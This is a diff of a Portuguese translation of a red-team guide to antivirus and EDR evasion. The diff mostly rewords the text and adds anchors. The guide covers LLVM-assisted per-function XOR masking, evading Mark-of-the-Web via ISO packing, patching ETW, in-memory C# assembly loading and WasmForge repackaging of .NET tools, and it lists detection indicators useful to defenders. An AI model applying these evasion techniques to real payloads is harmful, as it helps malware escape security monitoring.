 > 🛈  O ConfuserEx produz um atributo personalizado chamado `ConfusedByAttribute`, que pode ser usado como IOC para fazer a triagem automática de amostras.
 
-#### Comando de uma linha
+#### <span class="translation-source-anchor" id="one-liner"></span>Comando de uma linha
 ```bash
 autotok.sh Confused.exe  # wrapper that performs the 3 steps above sequentially
 ```
 
 ---
 
-- [**InvisibilityCloak**](https://github.com/h4wkst3r/InvisibilityCloak)**: ofuscador C#**
-- [**Obfuscator-LLVM**](https://github.com/obfuscator-llvm/obfuscator): O objetivo deste projeto é fornecer um fork de código aberto da suíte de compilação [LLVM](http://www.llvm.org/) capaz de oferecer maior segurança de software por meio de [ofuscação de código](<http://en.wikipedia.org/wiki/Obfuscation_(software)>) e proteção contra adulteração.
-- [**ADVobfuscator**](https://github.com/andrivet/ADVobfuscator): ADVobfuscator demonstra como usar a linguagem `C++11/14` para gerar, em tempo de compilação, código ofuscado sem usar ferramentas externas e sem modificar o compilador.
-- [**obfy**](https://github.com/fritzone/obfy): Adiciona uma camada de operações ofuscadas geradas pelo framework de metaprogramação de templates do C++, o que tornará um pouco mais difícil a vida de quem quiser crackear o aplicativo.
-- [**Alcatraz**](https://github.com/weak1337/Alcatraz)**:** Alcatraz é um ofuscador de binários x64 capaz de ofuscar vários arquivos PE diferentes, incluindo: .exe, .dll, .sys
+- [**InvisibilityCloak**](https://github.com/h4wkst3r/InvisibilityCloak)**: ofuscador de C#**
+- [**Obfuscator-LLVM**](https://github.com/obfuscator-llvm/obfuscator): O objetivo deste projeto é fornecer um fork de código aberto do conjunto de compilação [LLVM](http://www.llvm.org/), capaz de aumentar a segurança do software por meio da [ofuscação de código](<http://en.wikipedia.org/wiki/Obfuscation_(software)>) e da proteção contra adulteração.
+- [**ADVobfuscator**](https://github.com/andrivet/ADVobfuscator): ADVobfuscator demonstra como usar a linguagem `C++11/14` para gerar código ofuscado em tempo de compilação, sem usar ferramentas externas e sem modificar o compilador.
+- [**obfy**](https://github.com/fritzone/obfy): Adiciona uma camada de operações ofuscadas, geradas pelo framework de metaprogramação de templates do C++, que tornará um pouco mais difícil a vida de quem quiser quebrar o aplicativo.
+- [**Alcatraz**](https://github.com/weak1337/Alcatraz)**:** Alcatraz é um ofuscador de binários x64 capaz de ofuscar vários tipos de arquivos PE, incluindo .exe, .dll e .sys.
 - [**metame**](https://github.com/a0rtega/metame): Metame é um mecanismo simples de código metamórfico para executáveis arbitrários.
-- [**ropfuscator**](https://github.com/ropfuscator/ropfuscator): ROPfuscator é um framework de ofuscação de código granular para linguagens compatíveis com LLVM, usando ROP (programação orientada a retorno). O ROPfuscator ofusca um programa no nível do código assembly, transformando instruções comuns em cadeias ROP, contrariando nossa concepção natural de fluxo de controle normal.
-- [**Nimcrypt**](https://github.com/icyguider/nimcrypt): Nimcrypt é um crypter de PE .NET escrito em Nim
-- [**inceptor**](https://github.com/klezVirus/inceptor)**:** Inceptor é capaz de converter EXE/DLL existentes em shellcode e carregá-los
+- [**ropfuscator**](https://github.com/ropfuscator/ropfuscator): ROPfuscator é um framework de ofuscação de código granular para linguagens compatíveis com LLVM, que usa ROP (programação orientada a retorno). O ROPfuscator ofusca um programa no nível do código assembly, transformando instruções comuns em cadeias ROP e frustrando nossa concepção natural do fluxo de controle normal.
+- [**Nimcrypt**](https://github.com/icyguider/nimcrypt): Nimcrypt é um crypter de PE .NET escrito em Nim.
+- [**inceptor**](https://github.com/klezVirus/inceptor)**:** O Inceptor consegue converter arquivos EXE/DLL existentes em shellcode e carregá-los.
 
-### Mascaramento próprio por função assistido pelo compilador LLVM
+### <span class="translation-source-anchor" id="llvm-compiler-assisted-per-function-self-masking"></span>Mascaramento individual de funções auxiliado pelo compilador LLVM
 
-Em vez de mascarar um implant inteiro apenas enquanto ele está ocioso, um backend X86 do LLVM modificado pode manter funções selecionadas mascaradas com XOR sempre que estiverem inativas. A PoC Function Peekaboo seleciona nomes desmanglados que contêm `REG_`, injeta stubs de entrada/saída independentes de posição em torno do código de máquina final e emite um único handler de mascaramento compartilhado em `.text`; as assinaturas no nível do código-fonte e a convenção de chamada Windows x64 permanecem inalteradas.<sup>[[38]](#references)[[39]](#references)</sup>
+Em vez de mascarar um implante inteiro apenas enquanto ele está inativo, um backend X86 do LLVM modificado pode manter as funções selecionadas mascaradas com XOR sempre que estiverem inativas. A prova de conceito Function Peekaboo seleciona nomes demangleados que contêm `REG_`, injeta stubs de entrada/saída independentes de posição em torno do código de máquina final e gera um manipulador de mascaramento compartilhado em `.text`; as assinaturas no nível do código-fonte e a convenção de chamada Windows x64 permanecem inalteradas.<sup>[[38]](#references)[[39]](#references)</sup>
 
-#### Transformação de fluxo de controle no backend
+#### <span class="translation-source-anchor" id="backend-control-flow-transformation"></span>Transformação do fluxo de controle no backend
 
-Isso deve ocorrer após a seleção de instruções e a otimização, pois a transformação precisa abranger **todos os retornos emitidos** e conhecer o layout x86 exato. Um `MachineFunctionPass` de pré-emissão encontra o último `MachineInstr::isReturn()`, exclui-o para que o caminho final continue até o epílogo anexado e substitui os retornos anteriores por `JMP_1 handler`. Mantenha qualquer desmontagem de pilha/frame gerada pelo compilador que anteceda cada retorno; redirecione somente a instrução de retorno.<sup>[[38]](#references)[[39]](#references)</sup>
+Isso deve ocorrer após a seleção de instruções e a otimização, porque a transformação precisa abranger **cada retorno emitido** e conhecer o layout x86 exato. Um `MachineFunctionPass` pré-emissão encontra o último `MachineInstr::isReturn()`, exclui-o para que o caminho final continue até o epílogo acrescentado e substitui os retornos anteriores por `JMP_1 handler`. Mantenha qualquer desmontagem de pilha/frame gerada pelo compilador que anteceda cada retorno; redirecione apenas a própria instrução de retorno.<sup>[[38]](#references)[[39]](#references)</sup>
 
-`X86AsmPrinter::emitFunctionBodyStart()` e `X86AsmPrinter::emitFunctionBodyEnd()` emitem os stubs por função, enquanto `emitEndOfAsmFile()` emite o handler. Símbolos compartilhados entre os estágios de emissão permitem que uma ramificação do prólogo aponte para o epílogo posterior; para um `je` near emitido manualmente, grave `0F 84` seguido da expressão MC de quatro bytes `target - address_after_je`. Chamadas e saltos para o handler podem, em vez disso, ser emitidos como objetos `MCInst` (`CALL64pcrel32` e `JMP_1`). Um pass deve retornar `false` para uma função não selecionada quando nada foi alterado; a PoC retorna `true` incorretamente nesse caso.<sup>[[38]](#references)[[39]](#references)</sup>
+`X86AsmPrinter::emitFunctionBodyStart()` e `emitFunctionBodyEnd()` emitem os stubs por função, enquanto `emitEndOfAsmFile()` emite o manipulador. Símbolos compartilhados entre etapas de emissão permitem que um desvio no prólogo aponte para o epílogo posterior; para um `je` próximo emitido manualmente, escreva `0F 84` seguido da expressão MC de quatro bytes `target - address_after_je`. Chamadas e saltos para o manipulador podem, em vez disso, ser emitidos como objetos `MCInst` (`CALL64pcrel32` e `JMP_1`). Uma passagem deve retornar `false` para uma função não selecionada quando nada foi alterado; a PoC retorna incorretamente `true` nesse caminho.<sup>[[38]](#references)[[39]](#references)</sup>
 
-#### Metadados e inicialização pré-CRT
+#### <span class="translation-source-anchor" id="metadata-and-pre-crt-initialization"></span>Metadados e inicialização pré-CRT
 
-A PoC coloca uma chave XOR e registros de 16 bytes contendo um ponteiro de função relocacionado pelo loader e um comprimento em tempo de execução em `.funcmeta`. Embora o campo C seja um `uint32_t`, o handler acessa um QWORD no deslocamento `+8` do registro, consumindo o comprimento e seu padding, e avança os registros em `0x10`. Os nomes das seções PE ocupam apenas oito bytes, então a busca em tempo de execução encontra `.funcmet`. Um patcher externo adiciona um `.stub` executável, salva o RVA do antigo ponto de entrada no stub e redireciona `AddressOfEntryPoint`; o stub PIC obtém a base da imagem de `gs:[0x60]` → `[PEB+0x10]`, percorre as importações PE32+ para resolver um `VirtualProtect` já importado e é executado antes do CRT.<sup>[[38]](#references)[[39]](#references)</sup>
+A PoC coloca uma chave XOR e registros de 16 bytes contendo um ponteiro para função relocacionado pelo carregador mais um comprimento de tempo de execução em `.funcmeta`. Embora o campo C seja um `uint32_t`, o manipulador acessa um QWORD no deslocamento `+8` do registro, consumindo o comprimento e o preenchimento, e avança os registros em incrementos de `0x10`. Os nomes das seções PE ocupam apenas oito bytes, então a busca em tempo de execução encontra `.funcmet`. Um patcher externo adiciona um `.stub` executável, salva o RVA do ponto de entrada antigo no stub e redireciona `AddressOfEntryPoint`; o stub PIC obtém a base da imagem de `gs:[0x60]` → `[PEB+0x10]`, percorre as importações PE32+ para resolver um `VirtualProtect` já importado e é executado antes do CRT.<sup>[[38]](#references)[[39]](#references)</sup>
 
-A inicialização define um sentinela em `gs:[0xE8]` e chama cada função dos metadados. O prólogo permanentemente legível registra o início da função em `gs:[0xF0]`, detecta o sentinela e ignora o corpo ainda descriptografado. O epílogo então usa `call handler`; depois que o handler salva 13 registradores (`0x68` bytes), o endereço de retorno em `[rsp+0x68]` é o fim da função transformada, de modo que `end - start` pode ser gravado no registro de metadados correspondente. O stub limpa o sentinela e salta para `ImageBase + original_entry_point_RVA` depois que todos os corpos foram mascarados.<sup>[[38]](#references)[[39]](#references)</sup>
+A inicialização define um sentinela em `gs:[0xE8]` e chama todas as funções dos metadados. Seu prólogo, permanentemente legível, registra o início da função em `gs:[0xF0]`, detecta o sentinela e ignora o corpo ainda não decodificado. O epílogo então usa `call handler`; depois que o manipulador salva 13 registradores (`0x68` bytes), o endereço de retorno em `[rsp+0x68]` é o fim da função transformada, de modo que `end - start` pode ser gravado no registro de metadados correspondente. O stub limpa o sentinela e salta para `ImageBase + original_entry_point_RVA` depois que todos os corpos tiverem sido mascarados.<sup>[[38]](#references)[[39]](#references)</sup>
 
-Durante uma chamada normal, o prólogo chama o mesmo handler simétrico para decodificar o corpo. O caminho final segue até o epílogo anexado, enquanto cada retorno anterior salta diretamente para o handler compartilhado. O epílogo normal também usa `jmp handler` em vez de `call`, de modo que, após mascarar novamente, o `ret` do handler consome o endereço de retorno do chamador original e preserva o resultado da função em `RAX`.<sup>[[38]](#references)[[39]](#references)</sup>
+Durante uma chamada normal, o prólogo chama o mesmo manipulador simétrico para decodificar o corpo. O caminho final segue para o epílogo anexado, enquanto cada retorno anterior salta diretamente para o manipulador compartilhado. O epílogo normal também usa `jmp handler`, em vez de `call`; assim, após remarcar, o `ret` do manipulador consome o endereço de retorno do chamador original e preserva o resultado da função em `RAX`.<sup>[[38]](#references)[[39]](#references)</sup>
 
-#### Primitiva de mascaramento e indicadores de análise
+#### <span class="translation-source-anchor" id="masking-primitive-and-analysis-indicators"></span>Primitiva de mascaramento e indicadores de análise
 
-O handler encontra o registro atual, pula o prólogo visível de tamanho fixo (neste build, `0x46` bytes), altera o restante para `PAGE_EXECUTE_READWRITE`, aplica XOR byte a byte usando o byte menos significativo da chave e, em seguida, define a proteção como `PAGE_EXECUTE_READ`. Assim, o mesmo loop decodifica na entrada e codifica em cada saída normal.<sup>[[38]](#references)[[39]](#references)</sup>
+O manipulador encontra o registro atual, ignora o prólogo visível fixo (`0x46` bytes nesta compilação), altera o restante para `PAGE_EXECUTE_READWRITE`, aplica XOR byte a byte usando o byte menos significativo da chave e, em seguida, define a proteção como `PAGE_EXECUTE_READ`. Assim, o mesmo laço decodifica na entrada e codifica em cada saída normal.<sup>[[38]](#references)[[39]](#references)</sup>
 
-Indicadores de alta relevância para esse design incluem:<sup>[[38]](#references)[[39]](#references)</sup>
+Indicadores de alta confiabilidade para este projeto incluem:<sup>[[38]](#references)[[39]](#references)</sup>
 
-- um ponto de entrada dentro de um `.stub` executável e uma seção `.funcmet` contendo uma chave e ponteiros relocacionados para `.text`;
-- análise do PEB, da tabela de importações e da tabela de seções antes do CRT, seguida de chamadas por meio de cada ponteiro dos metadados;
-- prólogos PIC idênticos de `call`/`pop` e muitos pontos de retorno redirecionados para um único handler;
-- gravações em `gs:[0xE8]`, `gs:[0xF0]` e `gs:[0xF8]`, seguidas por transições repetidas de `VirtualProtect` e gravações de XOR byte a byte em páginas executáveis respaldadas pela imagem.
+- um ponto de entrada dentro de um `.stub` executável e uma seção `.funcmet` contendo uma chave e ponteiros `.text` relocacionados;
+- análise do PEB, da tabela de importações e da tabela de seções antes do CRT, seguida de chamadas por meio de cada ponteiro de metadados;
+- prólogos PIC idênticos de `call`/`pop` e muitos pontos de retorno redirecionados para um único manipulador;
+- grava em `gs:[0xE8]`, `gs:[0xF0]` e `gs:[0xF8]`, seguido por transições repetidas de `VirtualProtect` e gravações XOR byte a byte em páginas executáveis respaldadas por imagem.
 
-Isso é uma evasão de scanners de memória, não uma proteção criptográfica: o arquivo modificado ainda contém o corpo original em texto claro, e um debugger pode interromper em `VirtualProtect` ou no loop XOR e despejar a função ativa. O XOR de byte único, os metadados legíveis e o limite fixo `0x46` também tornam a recuperação offline simples.<sup>[[38]](#references)[[39]](#references)</sup>
+Isso é evasão de scanners de memória, não proteção criptográfica: o arquivo corrigido ainda contém o corpo original em texto claro, e um depurador pode parar em `VirtualProtect` ou no loop XOR e despejar a função ativa. O XOR de byte único, os metadados legíveis e o limite fixo `0x46` também tornam a recuperação offline simples.<sup>[[38]](#references)[[39]](#references)</sup>
 
 > [!WARNING]
-> Os slots de TEB da PoC são locais à thread, mas as páginas de código modificadas são globais ao processo. Portanto, entradas concorrentes ou recursivas podem alternar novamente as instruções enquanto outra invocação está em execução; exceções e saídas não locais também podem ignorar a remascaragem. Uma implementação robusta deve sincronizar as transições, restaurar a proteção realmente retornada por `lpflOldProtect`, evitar comprimentos de stub codificados diretamente, auditar os caminhos `call` e `jmp` quanto ao alinhamento da pilha x64 e chamar `FlushInstructionCache` após reescrever bytes executáveis. A Microsoft atribui explicitamente ao chamador a responsabilidade pela coerência do cache de instruções quando o código executável é modificado.<sup>[[38]](#references)[[39]](#references)[[40]](#references)</sup>
+> Os slots TEB da PoC são locais à thread, mas as páginas de código modificadas são globais ao processo. Assim, entradas concorrentes ou recursivas podem alternar novamente as instruções enquanto outra invocação está em execução; exceções e saídas não locais também podem contornar a reaplicação da máscara. Uma implementação robusta precisa sincronizar as transições, restaurar a proteção realmente retornada por `lpflOldProtect`, evitar comprimentos de stub codificados fixamente, auditar os caminhos de `call` e `jmp` quanto ao alinhamento da pilha x64 e chamar `FlushInstructionCache` após reescrever bytes executáveis. A Microsoft atribui explicitamente ao chamador a responsabilidade pela coerência do cache de instruções quando o código executável é modificado.<sup>[[38]](#references)[[39]](#references)[[40]](#references)</sup>
 
-## SmartScreen & MoTW
+## <span class="translation-source-anchor" id="smartscreen--motw"></span>SmartScreen e MoTW
 
-Você talvez já tenha visto esta tela ao baixar executáveis da Internet e executá-los.
+Você talvez já tenha visto esta tela ao baixar alguns executáveis da internet e executá-los.
 
 O Microsoft Defender SmartScreen é um mecanismo de segurança destinado a proteger o usuário final contra a execução de aplicativos potencialmente maliciosos.
 
 <figure><img src="../images/image (664).png" alt=""><figcaption></figcaption></figure>
 
-O SmartScreen funciona principalmente com base na reputação, o que significa que aplicativos baixados com pouca frequência acionarão o SmartScreen, alertando e impedindo o usuário final de executar o arquivo (embora ainda seja possível executá-lo clicando em More Info -> Run anyway).
+O SmartScreen funciona principalmente com uma abordagem baseada em reputação, o que significa que aplicativos baixados com pouca frequência acionarão o SmartScreen, alertando e impedindo o usuário final de executar o arquivo (embora ainda seja possível executá-lo clicando em Mais informações -> Executar mesmo assim).
 
-**MoTW** (Mark of The Web) é um [Alternate Data Stream do NTFS](<https://en.wikipedia.org/wiki/NTFS#Alternate_data_stream_(ADS)>) chamado Zone.Identifier, criado automaticamente ao baixar arquivos da Internet, junto com a URL de origem do download.
+**MoTW** (Mark of The Web) é um [fluxo de dados alternativo do NTFS](<https://en.wikipedia.org/wiki/NTFS#Alternate_data_stream_(ADS)>) chamado Zone.Identifier, criado automaticamente ao baixar arquivos da internet, junto com a URL de onde foram baixados.
 
-<figure><img src="../images/image (237).png" alt=""><figcaption><p>Verificando o ADS Zone.Identifier de um arquivo baixado da Internet.</p></figcaption></figure>
+<figure><img src="../images/image (237).png" alt=""><figcaption><p>Verificação do ADS Zone.Identifier de um arquivo baixado da internet.</p></figcaption></figure>
 
 > [!TIP]
-> É importante observar que executáveis assinados com um certificado de assinatura **confiável** **não acionam o SmartScreen**.
+> É importante observar que executáveis assinados com um certificado de assinatura **confiável** **não acionarão o SmartScreen**.
 
-Uma maneira muito eficaz de impedir que seus payloads recebam o Mark of The Web é empacotá-los dentro de algum tipo de contêiner, como um ISO. Isso ocorre porque o Mark-of-the-Web (MOTW) **não pode** ser aplicado a volumes **que não sejam NTFS**.
+Uma maneira muito eficaz de impedir que seus payloads recebam a marca Mark of The Web é empacotá-los em algum tipo de contêiner, como uma ISO. Isso acontece porque a Mark-of-the-Web (MOTW) **não pode** ser aplicada a volumes **que não sejam NTFS** .
 
 <figure><img src="../images/image (640).png" alt=""><figcaption></figcaption></figure>
 
-[**PackMyPayload**](https://github.com/mgeeky/PackMyPayload/) é uma ferramenta que empacota payloads em contêineres de saída para evadir o Mark-of-the-Web.
+[**PackMyPayload**](https://github.com/mgeeky/PackMyPayload/) é uma ferramenta que empacota payloads em contêineres de saída para evadir a Mark-of-the-Web.
 
 Exemplo de uso:
 
@@ -573,51 +573,51 @@ Burning file onto ISO:
 [+] Generated file written to (size: 3420160): container.iso
 ```
 
-Aqui está uma demonstração de como contornar o SmartScreen empacotando payloads em arquivos ISO usando [PackMyPayload](https://github.com/mgeeky/PackMyPayload/)
+Veja uma demonstração de como contornar o SmartScreen empacotando payloads em arquivos ISO usando [PackMyPayload](https://github.com/mgeeky/PackMyPayload/)
 
 <figure><img src="../images/packmypayload_demo.gif" alt=""><figcaption></figcaption></figure>
 
 ## ETW
 
-Event Tracing for Windows (ETW) é um poderoso mecanismo de logging do Windows que permite que aplicativos e componentes do sistema **registrem eventos**. No entanto, ele também pode ser usado por produtos de segurança para monitorar e detectar atividades maliciosas.
+O Event Tracing for Windows (ETW) é um poderoso mecanismo de registro em log do Windows que permite que aplicativos e componentes do sistema **registrem eventos**. No entanto, ele também pode ser usado por produtos de segurança para monitorar e detectar atividades maliciosas.
 
-Assim como é possível desabilitar (contornar) o AMSI, também é possível fazer com que a função **`EtwEventWrite`** do processo em espaço de usuário retorne imediatamente sem registrar nenhum evento. Isso é feito aplicando um patch à função na memória para que ela retorne imediatamente, desabilitando efetivamente o logging do ETW para esse processo.
+Assim como é possível desativar (contornar) o AMSI, também é possível fazer com que a função **`EtwEventWrite`** do processo em espaço de usuário retorne imediatamente, sem registrar eventos. Isso é feito corrigindo a função na memória para que retorne imediatamente, desativando efetivamente o registro do ETW para esse processo.
 
 Você pode encontrar mais informações em **[https://blog.xpnsec.com/hiding-your-dotnet-etw/](https://blog.xpnsec.com/hiding-your-dotnet-etw/) e [https://github.com/repnz/etw-providers-docs/](https://github.com/repnz/etw-providers-docs/)**.<sup>[[33]](#references)[[34]](#references)</sup>
 
 
-## Reflexão de Assembly C#
+## <span class="translation-source-anchor" id="c-assembly-reflection"></span>Reflexão de assemblies em C#
 
-O carregamento de binários C# na memória é conhecido há bastante tempo e ainda é uma ótima maneira de executar suas ferramentas de post-exploitation sem ser detectado pelo AV.
+Carregar binários C# na memória é algo conhecido há bastante tempo e ainda é uma ótima maneira de executar suas ferramentas de pós-exploração sem ser detectado pelo antivírus.
 
-Como o payload será carregado diretamente na memória, sem tocar no disco, só precisaremos nos preocupar em aplicar um patch ao AMSI para todo o processo.
+Como o payload será carregado diretamente na memória, sem tocar no disco, só precisaremos nos preocupar em aplicar patches no AMSI para todo o processo.
 
-A maioria dos frameworks C2 (sliver, Covenant, metasploit, CobaltStrike, Havoc etc.) já oferece a capacidade de executar assemblies C# diretamente na memória, mas há diferentes maneiras de fazer isso:
+A maioria dos frameworks C2 (sliver, Covenant, metasploit, CobaltStrike, Havoc etc.) já permite executar assemblies C# diretamente na memória, mas há diferentes maneiras de fazer isso:
 
-- **Fork\&Run**
+- **Fork\&Executar**
 
-Isso envolve **iniciar um novo processo sacrificial**, injetar seu código malicioso de post-exploitation nesse novo processo, executar o código malicioso e, ao terminar, encerrar o novo processo. Isso tem vantagens e desvantagens. A vantagem do método fork and run é que a execução ocorre **fora** do processo do nosso implante Beacon. Isso significa que, se algo der errado durante nossa ação de post-exploitation ou ela for detectada, há uma **chance muito maior** de nosso **implante sobreviver.** A desvantagem é que há uma **chance maior** de ser detectado por **detecções comportamentais**.
+Isso envolve **iniciar um novo processo descartável**, injetar o código malicioso de pós-exploração nesse novo processo, executar o código malicioso e, ao terminar, encerrar o novo processo. Esse método tem vantagens e desvantagens. A vantagem do método fork and run é que a execução ocorre **fora** do processo do nosso implante Beacon. Isso significa que, se algo der errado ou for detectado durante a ação de pós-exploração, há uma **chance muito maior** de o nosso **implante sobreviver.** A desvantagem é que há uma **chance maior** de ser detectado por **detecções comportamentais**.
 
 <figure><img src="../images/image (215).png" alt=""><figcaption></figcaption></figure>
 
-- **Inline**
+- **Em linha**
 
-Isso consiste em injetar o código malicioso de post-exploitation **no próprio processo**. Dessa forma, você evita ter que criar um novo processo e submetê-lo à análise do AV, mas a desvantagem é que, se algo der errado durante a execução do payload, há uma **chance muito maior** de **perder seu beacon**, pois ele pode falhar.
+Consiste em injetar o código malicioso de pós-exploração **no próprio processo**. Assim, você evita criar um novo processo e submetê-lo à verificação do antivírus, mas a desvantagem é que, se algo der errado durante a execução do payload, há uma **chance muito maior** de **perder seu beacon** , pois ele pode falhar.
 
 <figure><img src="../images/image (1136).png" alt=""><figcaption></figcaption></figure>
 
 > [!TIP]
-> Se quiser saber mais sobre o carregamento de Assembly C#, confira este artigo [https://securityintelligence.com/posts/net-execution-inlineexecute-assembly/](https://securityintelligence.com/posts/net-execution-inlineexecute-assembly/) e o BOF InlineExecute-Assembly deles ([https://github.com/xforcered/InlineExecute-Assembly](https://github.com/xforcered/InlineExecute-Assembly))
+> Se quiser saber mais sobre o carregamento de assemblies C#, confira este artigo [https://securityintelligence.com/posts/net-execution-inlineexecute-assembly/](https://securityintelligence.com/posts/net-execution-inlineexecute-assembly/) e o BOF InlineExecute-Assembly ([https://github.com/xforcered/InlineExecute-Assembly](https://github.com/xforcered/InlineExecute-Assembly))
 
-Você também pode carregar Assemblies C# **pelo PowerShell**; confira [Invoke-SharpLoader](https://github.com/S3cur3Th1sSh1t/Invoke-SharpLoader) e [o vídeo de S3cur3th1sSh1t](https://www.youtube.com/watch?v=oe11Q-3Akuk).
+Você também pode carregar assemblies C# **pelo PowerShell**; confira [Invoke-SharpLoader](https://github.com/S3cur3Th1sSh1t/Invoke-SharpLoader) e [o vídeo de S3cur3th1sSh1t](https://www.youtube.com/watch?v=oe11Q-3Akuk).
 
-## Reempacotamento de ferramentas .NET em WebAssembly com NativeAOT (WasmForge)
+## <span class="translation-source-anchor" id="nativeaot-webassembly-repackaging-of-net-tools-wasmforge"></span>Reempacotamento de ferramentas .NET para WebAssembly com NativeAOT (WasmForge)
 
-As técnicas normais de `execute-assembly` mantêm MSIL reconhecível e acabam inicializando um CLR. **WasmForge** altera a base de execução: migra um projeto C# para o destino experimental NativeAOT-LLVM WASI, compila-o antecipadamente para WebAssembly e incorpora esse módulo em um host PE para Windows baseado no Wazero. O processo resultante não precisa do CLR, do JIT nem do host `dotnet` do alvo; portanto, regras baseadas apenas em nomes de assemblies gerenciados, carregamento do CLR, AMSI ou ETW do .NET perdem visibilidade direta. Essa é uma técnica de evasão e empacotamento, não um bypass de limite de privilégio: o ambiente convidado mantém as permissões e o comportamento observável do sistema operacional da ferramenta original.<sup>[[44]](#references)[[45]](#references)</sup>
+As técnicas convencionais de `execute-assembly` mantêm MSIL reconhecível e, por fim, inicializam um CLR. O **WasmForge** altera a plataforma de execução: migra um projeto C# para o destino experimental NativeAOT-LLVM WASI, compila-o antecipadamente para WebAssembly e incorpora esse módulo em um host PE do Windows baseado em Wazero. O processo resultante não precisa do CLR, do JIT nem do host `dotnet` do sistema de destino, portanto, as regras baseadas apenas em nomes de assemblies gerenciados, carregamento do CLR, AMSI ou ETW do .NET perdem visibilidade direta. Esta é uma técnica de evasão/empacotamento, não uma forma de contornar limites de privilégios — o código convidado mantém as permissões e o comportamento observável do sistema operacional da ferramenta original.<sup>[[44]](#references)[[45]](#references)</sup>
 
-### Compilando um projeto C#
+### <span class="translation-source-anchor" id="building-a-c-project"></span>Compilar um projeto C#
 
-O caminho de compilação recomendado é o ambiente Docker do projeto, pois ele inclui o SDK do .NET 10, o workload NativeAOT-LLVM, o WASI SDK 24.0, o linker e as dependências de assinatura. Um `.csproj` é detectado automaticamente; a compilação em uma única etapa executa a migração, a aplicação de patches de compatibilidade, a compilação para WASM, a criação do PE e a assinatura.<sup>[[45]](#references)</sup>
+O caminho de compilação recomendado é o ambiente Docker do projeto, pois inclui o SDK do .NET 10, a carga de trabalho NativeAOT-LLVM, o WASI SDK 24.0, o linker e as dependências de assinatura. Um arquivo `.csproj` é detectado automaticamente; a compilação em uma única etapa realiza a migração, a aplicação de patches de compatibilidade, a compilação WASM, a criação do PE e a assinatura.<sup>[[45]](#references)</sup>
 
 ```bash
 # From the WasmForge repository
@@ -629,18 +629,18 @@ GOOS=windows GOARCH=amd64 ./wasmforge build --win32-apis \
   -o seatbelt.exe /path/to/Seatbelt/Seatbelt/
 ```
 
-Para solucionar problemas ou revisar o código gerado, divida o processo em `wasmforge dotnet-migrate <dir>`, `wasmforge dotnet-patch <dir>`, `dotnet publish -c Release -r wasi-wasm` e, por fim, `wasmforge build --wasm <module> --nativeaot --win32-apis -o <output.exe>`. A imagem de build também usa um wrapper `wasm-component-ld` para evitar a codificação de componentes WASI Preview 2 e produzir o módulo simples esperado pelo runtime incorporado.<sup>[[44]](#references)[[45]](#references)</sup>
+Para solucionar problemas ou revisar o código gerado, divida o processo em `wasmforge dotnet-migrate <dir>`, `wasmforge dotnet-patch <dir>`, `dotnet publish -c Release -r wasi-wasm` e um `wasmforge build --wasm <module> --nativeaot --win32-apis -o <output.exe>` final. A imagem de compilação também usa um wrapper `wasm-component-ld` para evitar a codificação de componentes do WASI Preview 2 e produzir o módulo simples esperado pelo runtime incorporado.<sup>[[44]](#references)[[45]](#references)</sup>
 
-### Fazendo a ponte entre wasm32 C# e x64 Win32
+### <span class="translation-source-anchor" id="bridging-wasm32-c-to-x64-win32"></span>Conectando C# wasm32 ao Win32 x64
 
-Esta não é uma recompilação transparente. NativeAOT-WASI não oferece alguns recursos da BCL voltados para Windows ou os altera, e um guest wasm32 normalmente aloca slots de ponteiro de quatro bytes, enquanto APIs x64 podem retornar ponteiros de oito bytes. WasmForge aborda ambos os problemas com as seguintes camadas geradas:<sup>[[44]](#references)</sup>
+Não se trata de uma recompilação transparente. O NativeAOT-WASI não oferece alguns recursos da BCL voltados ao Windows, ou os altera, e um código convidado wasm32 normalmente aloca slots de ponteiro de quatro bytes, enquanto as APIs x64 podem retornar ponteiros de oito bytes. O WasmForge resolve ambos os problemas com as seguintes camadas geradas:<sup>[[44]](#references)</sup>
 
-1. Um patcher de código-fonte corrige diferenças semânticas específicas de AOT e redireciona chamadas incompatíveis de registry, pipes, WMI, identidade, serviços de diretório, versão de arquivo, LSA e outras semelhantes para helpers `Wf*`.
-2. Um scanner de P/Invoke gera mapeamentos `DirectPInvoke` do NativeAOT para que chamadas `[DllImport]` sejam vinculadas a símbolos de bridge C vinculados, em vez de carregar dinamicamente a DLL declarada dentro do guest.
-3. Ponteiros vinculados ao host usam `ulong` em C# e `uint64_t` em C. Um dispatcher genérico encaminha a chamada ao handler Win32 do host; um `out8_mask` marca os slots de saída genuínos de oito bytes cujas metades superiores devem ser preservadas. Saídas não marcadas no formato wasm32 usam proteção de snapshot/restauração para que uma gravação x64 não corrompa os quatro bytes adjacentes.
-4. Bridges dedicadas do host tratam operações que não se encaixam no dispatch genérico de syscall, como acesso ao cache de tickets LSA, operações Kerberos/BCrypt com resultados estruturados, tráfego TCP KDC e consultas LDAP.
+1. Um patcher de código-fonte corrige diferenças semânticas específicas de AOT e redireciona chamadas não suportadas de registro, pipes, WMI, identidade, serviços de diretório, versão de arquivo, LSA e similares para auxiliares `Wf*`.
+2. Um scanner de P/Invoke gera mapeamentos `DirectPInvoke` do NativeAOT, de modo que chamadas `[DllImport]` sejam vinculadas a símbolos de ponte C incluídos na compilação, em vez de carregar dinamicamente a DLL declarada dentro do ambiente convidado.
+3. Os ponteiros vinculados ao host usam `ulong` em C# e `uint64_t` em C. Um despachante genérico encaminha a chamada para o manipulador Win32 do host; uma `out8_mask` marca os slots de saída reais de oito bytes cujas metades superiores devem ser preservadas. Saídas não marcadas com formato wasm32 usam proteção de captura/restauração, para que uma gravação x64 não corrompa os quatro bytes adjacentes.
+4. Pontes dedicadas no host tratam operações que não se encaixam no despacho genérico de chamadas de sistema, como acesso ao cache de tíquetes LSA, operações Kerberos/BCrypt com resultados estruturados, tráfego TCP do KDC e consultas LDAP.
 
-Por exemplo, um wrapper para `version.dll!VerQueryValueW` passa quatro endereços do host e define os bits 2 e 3 (`0xC`), pois o ponteiro de valor e o comprimento são slots de saída de oito bytes. O próprio wrapper permanece genérico e delega o nome da DLL, o nome da exportação, os argumentos e a máscara a `wf_call_v2`; o host faz a tradução de ponteiros e invoca a API nativa.<sup>[[44]](#references)</sup>
+Por exemplo, um wrapper para `version.dll!VerQueryValueW` passa quatro endereços do host e define os bits 2 e 3 (`0xC`), pois o ponteiro do valor e o comprimento são slots de saída de oito bytes. O próprio wrapper permanece genérico e delega o nome da DLL, o nome da exportação, os argumentos e a máscara a `wf_call_v2`; o host faz a tradução dos ponteiros e invoca a API nativa.<sup>[[44]](#references)</sup>
 
 ```c
 uint32_t version_VerQueryValueW_v2(uint64_t block, uint64_t subblock,
@@ -650,21 +650,21 @@ uint32_t version_VerQueryValueW_v2(uint64_t block, uint64_t subblock,
 }
 ```
 
